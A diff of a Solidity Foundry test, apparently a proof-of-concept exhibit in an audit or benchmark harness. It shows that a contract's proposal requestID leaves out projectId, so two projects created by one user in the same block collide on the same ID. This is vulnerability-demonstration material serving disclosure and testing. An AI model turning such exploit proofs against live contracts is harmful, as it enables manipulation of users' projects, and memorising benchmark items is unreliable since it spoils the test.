@@ -1,30 +1,42 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_185_L08_r2 is ExhibitHarness {
+    address internal attacker;
+
+    string internal constant BASE64_PROPOSAL = "eyJ0eXBlIjoiREEifQ==";
+    string internal constant SERVER_URL = "https://app.crestal.network";
+
     function exploit() internal override {
+        attacker = address(0xA77AC);
+
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        address attacker = address(0xBEEF);
-        bytes32 P1 = keccak256("proj-l08-a");
-        bytes32 P2 = keccak256("proj-l08-b");
-        string memory param = "same-param";
-        string memory url = "http://x";
+        // Two distinct projects created by the same user in the same block.
+        // proposalRequest() derives requestID from
+        // keccak256(timestamp, userAddress, base64RecParam, chainid) -- projectId is omitted.
+        bytes32 projectA = bytes32(uint256(0xAAA1));
+        bytes32 projectB = bytes32(uint256(0xBBB2));
 
-        // Two different projects, same block, same user, same base64RecParam.
-        // proposalRequest hash omits projectId, so requestIDs collide.
-        vm.prank(attacker);
-        bytes32 rid1 = blueprint.createProjectIDAndProposalRequest(P1, param, url);
+        vm.startPrank(attacker);
+        bytes32 reqA = blueprint.createProjectIDAndProposalRequest(projectA, BASE64_PROPOSAL, SERVER_URL);
+        bytes32 reqB = blueprint.createProjectIDAndProposalRequest(projectB, BASE64_PROPOSAL, SERVER_URL);
+        vm.stopPrank();
 
-        vm.prank(attacker);
-        bytes32 rid2 = blueprint.createProjectIDAndProposalRequest(P2, param, url);
+        // Root cause: identical requestID for two different projects.
+        assertEq(reqA, reqB, "requestID did not collide across distinct projects in same block");
 
-        assertEq(rid1, rid2, "proposal requestIDs should collide across projects");
-
-        (, bytes32 storedRid1, ) = blueprint.getProjectInfo(P1);
-        (, bytes32 storedRid2, ) = blueprint.getProjectInfo(P2);
-        assertEq(storedRid1, storedRid2, "stored requestProposalIDs should collide");
+        // Both projects now point at the same requestProposalID.
+        (, bytes32 storedA, ) = blueprint.getProjectInfo(projectA);
+        (, bytes32 storedB, ) = blueprint.getProjectInfo(projectB);
+        assertEq(storedA, storedB, "projects do not share the same requestProposalID");
+        assertEq(storedA, reqA, "stored requestProposalID mismatch");
     }
 }
